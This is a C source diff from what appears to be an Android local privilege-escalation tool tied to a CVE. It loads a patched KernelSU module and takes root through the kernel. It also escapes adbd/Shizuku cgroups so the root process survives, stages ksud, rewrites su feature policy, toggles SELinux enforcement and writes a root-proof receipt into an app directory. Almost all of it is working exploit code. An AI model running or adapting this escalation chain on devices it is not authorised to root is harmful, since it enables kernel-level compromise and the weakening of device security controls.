@@ -24,6 +24,7 @@
 #include <errno.h>
 #include <fcntl.h>
 #include <signal.h>
+#include <stdarg.h>
 #include <stdint.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -47,6 +48,11 @@
 
 #define KO_PATCHED "/data/local/tmp/99491-ksu-patched.ko"
 #define KSUD_STAGE "/data/local/tmp/99491-ksud"
+#define APP_PROOF "CVE99491_APP_ROOT_PROOF"
+/* KernelSU Next late-load daemonizes: its module stages share a 35s boot
+ * deadline, then it force-stops and restarts the manager.  Wait long enough
+ * for that restart before touching ksud, su, SELinux or feature config. */
+#define LATE_LOAD_WAIT_MS 45000L
 
 extern int ko_patch_cli(int argc, char **argv);
 extern unsigned long long g_slide;
@@ -59,6 +65,8 @@ static char g_self_exe[512];
 static int g_manager_appid;
 static char g_module_sha[65];
 static char g_flavor[32];
+
+static void write_app_receipt(void);
 
 /* ---------------------------------------------------------------- SHA-256 */
 
@@ -194,6 +202,105 @@ static long now_ms(void)
 
     clock_gettime(CLOCK_MONOTONIC, &ts);
     return ts.tv_sec * 1000L + ts.tv_nsec / 1000000L;
+}
+
+/* Endgame progress log in the app private files dir next to root.receipt
+ * (root.endgame.log).  The app reads it directly, so the reason for a
+ * failure stays visible even after Shizuku has stopped. */
+static int elog_path(char *out, size_t cap)
+{
+    const char *r = getenv("CVE_RECEIPT_FILE");
+    const char *suf;
+    size_t base;
+
+    if (!r || !*r)
+        return -1;
+    suf = strstr(r, "/root.receipt");
+    if (!suf || strcmp(suf, "/root.receipt") != 0)
+        return -1;
+    base = (size_t)(suf - r);
+    if (base + 24 >= cap)
+        return -1;
+    memcpy(out, r, base);
+    strcpy(out + base, "/root.endgame.log");
+    return 0;
+}
+
+static void elog_reset(void)
+{
+    char path[600];
+    int fd;
+
+    if (elog_path(path, sizeof(path)) != 0)
+        return;
+    fd = open(path, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    if (fd >= 0) {
+        (void)fchmod(fd, 0644);
+        close(fd);
+    }
+}
+
+static void elog(const char *fmt, ...)
+{
+    char path[600], line[1024];
+    struct timespec ts;
+    va_list ap;
+    int n, fd;
+
+    if (elog_path(path, sizeof(path)) != 0)
+        return;
+    clock_gettime(CLOCK_REALTIME, &ts);
+    n = snprintf(line, sizeof(line), "[%ld.%03ld] ",
+                 (long)ts.tv_sec, ts.tv_nsec / 1000000L);
+    if (n < 0)
+        return;
+    va_start(ap, fmt);
+    n += vsnprintf(line + n, sizeof(line) - (size_t)n - 1, fmt, ap);
+    va_end(ap);
+    if (n < 0)
+        return;
+    if ((size_t)n >= sizeof(line) - 1)
+        n = (int)sizeof(line) - 2;
+    line[n++] = '\n';
+    fd = open(path, O_WRONLY | O_CREAT | O_APPEND, 0644);
+    if (fd >= 0) {
+        (void)!write(fd, line, (size_t)n);
+        (void)fchmod(fd, 0644);
+        close(fd);
+    }
+}
+
+/* Move this root process out of the shell/Shizuku cgroup before late-load.
+ * Shizuku and every process started from its shell share the adbd session
+ * cgroup; when that session ends during late-load (the manager restart),
+ * Android kills the whole cgroup, even after setsid().  ksud does the same
+ * switch in su/unload/late-load so its processes survive their parent shell. */
+static void escape_cgroups(void)
+{
+    static const char *const paths[] = {
+        "/acct/cgroup.procs",
+        "/dev/cg2_bpf/cgroup.procs",
+        "/sys/fs/cgroup/cgroup.procs",
+        "/dev/memcg/apps/cgroup.procs",
+        NULL
+    };
+    char pid[32];
+    int n = snprintf(pid, sizeof(pid), "%d", (int)getpid());
+    int moved = 0;
+
+    if (n <= 0 || (size_t)n >= sizeof(pid))
+        return;
+    for (int i = 0; paths[i]; i++) {
+        int fd = open(paths[i], O_WRONLY | O_CLOEXEC);
+
+        if (fd < 0)
+            continue;
+        if (write(fd, pid, (size_t)n) == n)
+            moved++;
+        close(fd);
+    }
+    printf("[ksu] cgroup escape writes=%d\n", moved);
+    elog("cgroup escape writes=%d", moved);
 }
 
 static int copy_file(const char *src, const char *dst, int mode)
@@ -333,11 +440,12 @@ static int stage_cmd(const char *cmd, char *out, size_t cap, long timeout_ms)
     return run_argv(av, out, cap, timeout_ms);
 }
 
-static int su_cmd(const char *cmd, char *out, size_t cap)
+static int su_cmd_timeout(const char *cmd, char *out, size_t cap,
+                          long timeout_ms)
 {
     char *av[] = { (char *)"/system/bin/su", (char *)"-c", (char *)cmd, NULL };
 
-    return run_argv(av, out, cap, 10000);
+    return run_argv(av, out, cap, timeout_ms);
 }
 
 static int module_live(void)
@@ -386,6 +494,19 @@ static int grant_root(void)
            (int)getuid(), (int)geteuid());
     close(fd);
     return (g == 0 || geteuid() == 0) ? 0 : -1;
+}
+
+/* Take root from the live kernel itself and leave the shell/Shizuku cgroup:
+ * cleanup must not depend on su (late-load restarts the manager) and must
+ * survive the end of Shizuku's session.  Returns 0 when this parent is root
+ * and switched its cgroup. */
+static int parent_take_root(void)
+{
+    if (grant_root() != 0 || geteuid() != 0)
+        return -1;
+    g_su_ok = 0;
+    escape_cgroups();
+    return 0;
 }
 
 static int self_dir(char *out, size_t cap)
@@ -815,28 +936,44 @@ static void ensure_ksud_path(void)
  * appears, if the manager was not running), late-load is still applying module
  * scripts.  Waiting here prevents the auto soft reboot from racing late-load,
  * which otherwise leaves modules half-applied until a second soft reboot. */
+/* Find the manager process by matching the full package name in
+ * /proc/<pid>/cmdline.  No fork, no shell and no su: late-load restarts the
+ * manager, and a su probe in that window can block.  cmdline keeps the full
+ * package name, unlike the 15-byte comm field. */
 static int manager_pid(void)
 {
-    char out[128], cmd[192], *p, *e;
-    char *av[] = { (char *)"/system/bin/sh", (char *)"-c", cmd, NULL };
-    long v;
+    DIR *d;
+    struct dirent *e;
+    int found = -1;
 
     if (!g_manager_pkg[0])
         return -1;
-    /* Do not go through su here: late-load force-stops/restarts the manager,
-     * and a su request issued in that window can sit waiting for the manager
-     * that is exactly what we are waiting on.  pidof itself needs no root. */
-    snprintf(cmd, sizeof(cmd), "pidof '%s' 2>/dev/null", g_manager_pkg);
-    if (run_argv(av, out, sizeof(out), 5000) != 0)
+    d = opendir("/proc");
+    if (!d)
         return -1;
-    for (p = out; *p && (*p < '0' || *p > '9'); p++)
-        ;
-    if (!*p)
-        return -1;
-    v = strtol(p, &e, 10);
-    if (e == p || v <= 0 || v >= 0x7fffffffL)
-        return -1;
-    return (int)v;
+    while ((e = readdir(d)) != NULL) {
+        char path[64], buf[256];
+        ssize_t n;
+        int fd;
+
+        if (e->d_name[0] < '0' || e->d_name[0] > '9')
+            continue;
+        snprintf(path, sizeof(path), "/proc/%s/cmdline", e->d_name);
+        fd = open(path, O_RDONLY | O_CLOEXEC);
+        if (fd < 0)
+            continue;
+        n = read(fd, buf, sizeof(buf) - 1);
+        close(fd);
+        if (n <= 0)
+            continue;
+        buf[n] = 0;
+        if (strcmp(buf, g_manager_pkg) == 0) {
+            found = atoi(e->d_name);
+            break;
+        }
+    }
+    closedir(d);
+    return found;
 }
 
 static int su_root_ready(void)
@@ -845,7 +982,7 @@ static int su_root_ready(void)
     long v;
 
     out[0] = 0;
-    if (su_cmd("id -u", out, sizeof(out)) != 0)
+    if (su_cmd_timeout("id -u", out, sizeof(out), 10000) != 0)
         return 0;
     v = strtol(out, &e, 10);
     return e != out && v == 0;
@@ -853,27 +990,36 @@ static int su_root_ready(void)
 
 static void wait_late_load_complete(int before)
 {
-    int now = -1, changed = 0;
+    long start = now_ms();
+    long dl = start + LATE_LOAD_WAIT_MS;
+    long next_log = start + 5000L;
+    int now = -1;
 
     printf("[ksu] waiting for late-load completion (manager pid=%d)\n", before);
-    for (int i = 0; i < 240; i++) {
+    elog("late-load wait start manager_pid=%d budget_ms=%ld", before,
+         LATE_LOAD_WAIT_MS);
+    /* Do not run su here: while late-load restarts the manager, a su probe
+     * can block for its full timeout and make the app miss the receipt. */
+    while (now_ms() < dl) {
         now = manager_pid();
-        if (!changed && now > 0 && (before <= 0 || now != before)) {
-            changed = 1;
-            printf("[ksu] manager restarted: pid %d -> %d; waiting for su\n",
+        if (now > 0 && (before <= 0 || now != before)) {
+            printf("[ksu] late-load restart observed: manager pid %d -> %d\n",
                    before, now);
-        }
-        if (changed && (i % 4 == 0) && su_root_ready()) {
-            printf("[ksu] late-load complete: manager pid %d -> %d\n", before,
-                   now);
+            elog("late-load restart observed: manager pid %d -> %d", before,
+                 now);
             return;
         }
-        if (i && i % 20 == 0)
-            printf("[ksu] late-load: still waiting (manager pid=%d)\n", now);
+        if (now_ms() >= next_log) {
+            elog("late-load wait: manager pid=%d elapsed_ms=%ld", now,
+                 now_ms() - start);
+            next_log += 5000L;
+        }
         usleep(250000);
     }
     printf("[ksu] late-load completion not observed (manager pid=%d); continuing anyway\n",
            now);
+    elog("late-load not observed within %ld ms (manager pid=%d); continuing",
+         LATE_LOAD_WAIT_MS, now);
 }
 
 /* stage_install() runs once in the root child and again in the parent.  Without
@@ -913,8 +1059,9 @@ static int write_stage_marker(const char *marker)
              g_flavor[0] ? g_flavor : "unknown",
              g_manager_pkg[0] ? g_manager_pkg : "unknown",
              g_manager_appid, g_module_sha, marker);
-    if (stage_cmd(cmd, out, sizeof(out), 10000) != 0) {
+    if (stage_cmd(cmd, out, sizeof(out), 8000) != 0) {
         printf("[ksu] warning: cannot write stage marker %s\n", marker);
+        elog("stage marker write failed");
         return -1;
     }
     return 0;
@@ -988,7 +1135,7 @@ static int restore_feature_snapshot(void)
                      "cp -f /data/adb/ksu/.feature_config.1root.bak /data/adb/ksu/.feature_config && "
                      "rm -f /data/adb/ksu/.feature_config.1root.bak || exit 1; "
                      "/data/adb/ksud feature load >/dev/null 2>&1 || exit 2; fi",
-                     out, sizeof(out), 15000);
+                     out, sizeof(out), 8000);
 }
 
 /* Success path: restore the saved shell policy for next boot and leave
@@ -1002,7 +1149,7 @@ static int finalize_feature_config(void)
         printf("[ksu] feature snapshot restore rc=%d; keeping current feature state\n", rc);
     return stage_cmd("/data/adb/ksud feature set shell_su_adb_only 0 >/dev/null 2>&1; "
                      "/data/adb/ksud feature save >/dev/null 2>&1",
-                     out, sizeof(out), 15000);
+                     out, sizeof(out), 8000);
 }
 
 static int stage_install(void)
@@ -1013,6 +1160,7 @@ static int stage_install(void)
 
     if (have_marker && access(marker, F_OK) == 0) {
         printf("[ksu] stage already applied this boot; skipping duplicate setup\n");
+        elog("stage already applied this boot; skipping duplicate setup");
         return 0;
     }
     ensure_ksud_path();
@@ -1068,9 +1216,12 @@ static int stage_install(void)
                  g_ksud, g_manager_pkg);
         rc = stage_cmd(cmd, out, sizeof(out), 45000);
         printf("[ksu] ksud late-load rc=%d: %s\n", rc, out);
+        elog("ksud late-load rc=%d before_pid=%d", rc, before);
         late_ok = rc == 0;
         if (late_ok)
             wait_late_load_complete(before);
+        else
+            elog("late-load failed rc=%d; using fallback stages", rc);
     }
 
     (void)stage_cmd("/data/adb/ksud feature set su_compat 1; "
@@ -1078,7 +1229,8 @@ static int stage_install(void)
                     "/data/adb/ksud feature set shell_su_adb_only 0; "
                     "/data/adb/ksud feature set zygisk 1 2>/dev/null; "
                     "/data/adb/ksud feature set zygisk_next 1 2>/dev/null",
-                    out, sizeof(out), 15000);
+                    out, sizeof(out), 10000);
+    elog("feature policy applied after late-load");
 
     /* late-load already runs handle_updated_modules(), the late-load,
      * post-mount, service and boot-completed module stages, feature init,
@@ -1102,7 +1254,7 @@ static int stage_install(void)
                         out, sizeof(out), 10000);
     }
     (void)stage_cmd("/data/adb/ksud debug mark refresh", out, sizeof(out),
-                    10000);
+                    5000);
 
     /* late-load restarts the manager itself. Only force-stop here when the
      * fallback path was used so the manager still re-reads fresh state. */
@@ -1115,6 +1267,9 @@ static int stage_install(void)
         printf("[ksu] stage marker written: flavor=%s manager=%s appid=%d\n",
                g_flavor[0] ? g_flavor : "unknown", g_manager_pkg,
                g_manager_appid);
+        elog("stage marker written: flavor=%s manager=%s appid=%d",
+             g_flavor[0] ? g_flavor : "unknown", g_manager_pkg,
+             g_manager_appid);
     }
     return 0;
 }
@@ -1323,8 +1478,9 @@ static int query_manager_appid(int *appid)
         return -1;
     snprintf(cmd, sizeof(cmd), "%s --ksu-get-appid", self);
     out[0] = 0;
-    rc = stage_cmd(cmd, out, sizeof(out), 10000);
+    rc = stage_cmd(cmd, out, sizeof(out), 8000);
     printf("[ksu] manager appid query rc=%d: %s", rc, out);
+    elog("manager appid query rc=%d out=%s", rc, out);
     if (rc != 0)
         return -1;
     p = strstr(out, "appid=");
@@ -1349,8 +1505,9 @@ static int request_manager_appid_set(int appid)
         return -1;
     snprintf(cmd, sizeof(cmd), "%s --ksu-set-appid %d", self, appid);
     out[0] = 0;
-    rc = stage_cmd(cmd, out, sizeof(out), 10000);
+    rc = stage_cmd(cmd, out, sizeof(out), 8000);
     printf("[ksu] manager appid update rc=%d: %s", rc, out);
+    elog("manager appid update rc=%d out=%s", rc, out);
     return rc;
 }
 
@@ -1383,19 +1540,109 @@ static int ensure_manager_appid(int target)
 
 /* --------------------------------------------------------- parent finish */
 
+static int receipt_path_ok(const char *p)
+{
+    const char *marker;
+    const unsigned char *q;
+
+    if (!p || !*p || strlen(p) >= 500)
+        return 0;
+    if (strncmp(p, "/data/user/0/", 13) != 0 &&
+        strncmp(p, "/data/data/", 11) != 0)
+        return 0;
+    marker = strstr(p, "/files/root.receipt");
+    if (!marker || strcmp(marker, "/files/root.receipt") != 0)
+        return 0;
+    for (q = (const unsigned char *)p; *q; q++) {
+        if ((*q >= 'a' && *q <= 'z') || (*q >= 'A' && *q <= 'Z') ||
+            (*q >= '0' && *q <= '9') || *q == '.' || *q == '_' ||
+            *q == '-' || *q == '/')
+            continue;
+        return 0;
+    }
+    return 1;
+}
+
+static int pkg_token_ok(const char *p)
+{
+    const unsigned char *q;
+
+    if (!p || !*p || strlen(p) >= 128)
+        return 0;
+    for (q = (const unsigned char *)p; *q; q++) {
+        if ((*q >= 'a' && *q <= 'z') || (*q >= '0' && *q <= '9') ||
+            *q == '.' || *q == '_')
+            continue;
+        return 0;
+    }
+    return 1;
+}
+
+static void write_app_receipt(void)
+{
+    const char *path = getenv("CVE_RECEIPT_FILE");
+    const char *mgr = (g_manager_pkg[0] && pkg_token_ok(g_manager_pkg))
+                          ? g_manager_pkg : "unknown";
+    char cmd[1400], out[256];
+    int rc;
+
+    if (!receipt_path_ok(path)) {
+        elog("receipt path rejected: %s", path ? path : "(null)");
+        return;
+    }
+    if (geteuid() != 0)
+        (void)grant_root();
+    if (geteuid() == 0) {
+        errno = 0;
+        int fd = open(path, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+
+        if (fd >= 0) {
+            char body[256];
+            int n = snprintf(body, sizeof(body),
+                             "result=done\nmanager=%s\nproof=%s\n",
+                             mgr, APP_PROOF);
+            if (n > 0 && (size_t)n < sizeof(body) &&
+                write(fd, body, (size_t)n) == n) {
+                (void)fchmod(fd, 0644);
+                close(fd);
+                printf("[ksu] receipt written\n");
+                elog("receipt written path=%s euid=0", path);
+                return;
+            }
+            elog("receipt direct write failed errno=%d", errno);
+            close(fd);
+        } else {
+            elog("receipt open failed errno=%d path=%s", errno, path);
+        }
+    } else {
+        elog("receipt direct write skipped euid=%d", (int)geteuid());
+    }
+    snprintf(cmd, sizeof(cmd),
+             "printf 'result=done\\nmanager=%s\\nproof=%s\\n' > '%s' && chmod 644 '%s'",
+             mgr, APP_PROOF, path, path);
+    out[0] = 0;
+    rc = stage_cmd(cmd, out, sizeof(out), 10000);
+    printf("[ksu] receipt write rc=%d\n", rc);
+    elog("receipt fallback rc=%d", rc);
+}
+
 int ksu_finish(void)
 {
     long dl = now_ms() + 20000L;
     char out[512];
     int ok = 0, restore_rc;
 
+    elog_reset();
+    elog("ksu_finish start uid=%d euid=%d", (int)getuid(), (int)geteuid());
     while (now_ms() < dl && !module_live())
         usleep(100000);
     if (!module_live()) {
         printf("[-] kernelsu module not live\n");
+        elog("module not live after 20s");
         return -1;
     }
     printf("[ksu] module live\n");
+    elog("module live");
 
     /* The victim child runs GRANT_ROOT and stages ksud itself, possibly
      * after the capcheck result reached us.  Give it time to finish before
@@ -1407,9 +1654,10 @@ int ksu_finish(void)
             break;
         }
         out[0] = 0;
-        if (su_cmd("id", out, sizeof(out)) == 0 &&
+        if (su_cmd_timeout("id", out, sizeof(out), 10000) == 0 &&
             strstr(out, "u:r:ksu:s0")) {
             printf("[ksu] su usable: %s\n", out);
+            elog("su usable: %s", out);
             g_su_ok = 1;
             break;
         }
@@ -1420,17 +1668,22 @@ int ksu_finish(void)
         printf("[-] BAD BOOT: KernelSU dispatcher out of the +-128MB branch range\n");
         printf("[-] the module landed too far from kernel text; RKP branch patch failed\n");
         printf("[-] su cannot come up on this boot: REBOOT the phone and run again\n");
+        elog("bad boot: dispatcher out of branch range");
         return -1;
     }
 
-    if (!g_su_ok) {
-        int st = grant_root();
-
-        if (st != 0 || geteuid() != 0) {
-            printf("[-] GRANT_ROOT failed and su is not usable\n");
-            return -1;
-        }
-        printf("[ksu] parent GRANT_ROOT ok\n");
+    /* Keep cleanup off su: after late-load restarts the manager, a su
+     * request can wait on the manager.  su is verified with a bounded probe
+     * at the end. */
+    if (parent_take_root() == 0) {
+        printf("[ksu] parent GRANT_ROOT ok; cleanup runs without su\n");
+        elog("parent GRANT_ROOT ok; cleanup runs without su");
+    } else if (!g_su_ok) {
+        printf("[-] GRANT_ROOT failed and su is not usable\n");
+        elog("GRANT_ROOT failed and su is not usable euid=%d", (int)geteuid());
+        return -1;
+    } else {
+        elog("parent GRANT_ROOT failed; cleanup falls back to su");
     }
 
     /* Always install/configure ksud for this module, even when su already
@@ -1439,38 +1692,51 @@ int ksu_finish(void)
      * ever created /data/adb/ksu or registered the manager with ksud. */
     if (stage_install() != 0) {
         printf("[-] stage install failed\n");
+        elog("stage install failed");
         (void)restore_feature_snapshot();
         return -1;
     }
+    elog("stage install done");
 
-    for (int i = 0; i < 60 && !ok; i++) {
-        out[0] = 0;
-        if (su_cmd("id -u", out, sizeof(out)) == 0) {
-            char *e;
-            long v = strtol(out, &e, 10);
+    {
+        long su_dl = now_ms() + 12000L;
 
-            if (e != out && v == 0)
-                ok = 1;
+        while (now_ms() < su_dl && !ok) {
+            out[0] = 0;
+            if (su_cmd_timeout("id -u", out, sizeof(out), 3000) == 0) {
+                char *e;
+                long v = strtol(out, &e, 10);
+
+                if (e != out && v == 0)
+                    ok = 1;
+            }
+            if (!ok)
+                usleep(250000);
         }
-        if (!ok)
-            usleep(250000);
     }
     if (!ok) {
         printf("[-] su root check failed\n");
+        elog("final su root check failed");
         (void)restore_feature_snapshot();
         return -1;
     }
     printf("[ksu] su -c id -u = 0\n");
+    elog("final su root check ok");
     if (ensure_manager_appid(g_manager_appid) != 0) {
         printf("[-] stage installed but live kernel manager appid mismatch\n");
+        elog("manager appid verification failed (want %d)", g_manager_appid);
         (void)restore_feature_snapshot();
         return 42;
     }
+    elog("manager appid verified: %d", g_manager_appid);
     (void)stage_cmd("echo 1 > /sys/fs/selinux/enforce", out, sizeof(out),
-                    10000);
+                    5000);
     printf("[ksu] selinux enforcing restored\n");
+    elog("selinux enforcing restored");
     restore_rc = finalize_feature_config();
     printf("[ksu] unknown-app su requests disabled; feature config rc=%d\n", restore_rc);
+    elog("feature config restored rc=%d", restore_rc);
+    write_app_receipt();
     printf("ROOT DONE\n");
     fflush(stdout);
     return 0;
@@ -1487,6 +1753,8 @@ int s26u_live(void)
     const char *module, *e;
     int appid = 0, ms, restore_rc;
 
+    elog_reset();
+    elog("s26u_live start uid=%d euid=%d", (int)getuid(), (int)geteuid());
     if (!module_live()) {
         printf("[-] live check: kernelsu module not live\n");
         return 1;
@@ -1527,10 +1795,16 @@ int s26u_live(void)
     if (!su_root_ready()) {
         printf("[-] kernelsu module is live but su is not usable\n");
         printf("[-] REBOOT REQUIRED: restart the phone, then run 99491 again\n");
+        elog("live: su not usable");
         return 42;
     }
     g_su_ok = 1;
     printf("[ksu] su usable on live module\n");
+    elog("live: su usable");
+    if (parent_take_root() == 0) {
+        printf("[ksu] live parent GRANT_ROOT ok; cleanup runs without su\n");
+        elog("live parent GRANT_ROOT ok; cleanup runs without su");
+    }
 
     if (ensure_manager_appid(appid) != 0)
         return 42;
@@ -1572,6 +1846,8 @@ int s26u_live(void)
     restore_rc = finalize_feature_config();
     printf("[ksu] unknown-app su requests disabled; feature config rc=%d\n",
            restore_rc);
+    elog("live: feature config restored rc=%d", restore_rc);
+    write_app_receipt();
     printf("ROOT DONE\n");
     fflush(stdout);
     return 0;
